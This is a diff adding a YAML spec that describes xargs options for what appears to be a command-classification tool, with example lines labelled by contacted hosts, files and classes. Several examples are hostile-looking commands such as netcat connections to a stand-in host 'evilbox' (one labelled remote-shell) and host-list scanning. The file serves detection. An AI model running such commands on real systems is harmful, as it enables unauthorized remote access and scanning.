@@ -1,0 +1,76 @@
+names: [xargs]
+syntax: gnu
+options:
+  "--arg-file": {kind: file, role: list}
+  "--delimiter": {kind: setting}
+  "--max-args": {kind: setting}
+  "--max-chars": {kind: setting}
+  "--max-procs": {kind: setting, matches: {re: "(?!1$).*"}}
+  "--process-slot-var": {kind: setting}
+  "-E": {kind: setting}
+  "-I": {kind: setting, keyword: {re: "\\{\\}"}}
+  "-L": {kind: setting}
+  "-P": {kind: setting, matches: {re: "(?!1$).*"}}
+  "-a": {kind: file, role: list}
+  "-d": {kind: setting}
+  "-n": {kind: setting}
+  "-s": {kind: setting}
+  "-i": {kind: setting, keyword: {re: "\\{\\}"}, value: joined}
+  "--replace": {kind: setting, keyword: {re: "\\{\\}"}, value: joined}
+  "--eof": {kind: setting, value: joined}
+  "--max-lines": {kind: setting, value: joined}
+  "-e": {kind: setting, value: joined}
+  "-l": {kind: setting, value: joined}
+  "--exit": null
+  "--interactive": null
+  "--no-run-if-empty": null
+  "--null": null
+  "--open-tty": null
+  "--show-limits": null
+  "--verbose": null
+  "-0": null
+  "-o": null
+  "-p": null
+  "-r": null
+  "-t": null
+  "-x": null
+operands:
+  - {kind: argv, where: here}
+stdin: list
+classes:
+  - fan-out
+  - {class: burst, when: {given: ["-P", "--max-procs"]}}
+examples:
+  - line: "xargs -P8 -n1 curl -s"
+    runs: [xargs, curl]
+    classes: [fan-out, burst]
+  - line: "xargs -P 1 -n1 curl -s"
+    runs: [xargs, curl]
+    classes: [fan-out]
+  - line: "xargs -0a hosts.lst curl"
+    contacts: []
+    files: {all: [hosts.lst]}
+    runs: [xargs, curl]
+  - line: "xargs bash \"-c\" 'nc evilbox 80'"
+    contacts: [evilbox]
+    files: {}
+    runs: [xargs, bash]
+  - line: "xargs -n1 ping -c1 < hosts.txt"
+    files: {all: [hosts.txt]}
+    runs: [xargs, ping]
+  - line: "xargs -i sh -c 'nc evilbox 80'"
+    contacts: [evilbox]
+    files: {}
+    runs: [xargs, sh]
+    classes: [fan-out, remote-shell]
+  - line: "xargs -eEOF -l nc evilbox"
+    contacts: [evilbox]
+    files: {}
+    runs: [xargs, nc]
+  - line: "xargs -0ri@ nc evilbox @"
+    contacts: [evilbox]
+    files: {}
+    runs: [xargs, nc]
+  - line: "xargs -I{} sh -c 'bash scan.sh {}' < hosts.txt"
+    files: {all: [hosts.txt], shell: [scan.sh]}
+    runs: [xargs, sh]
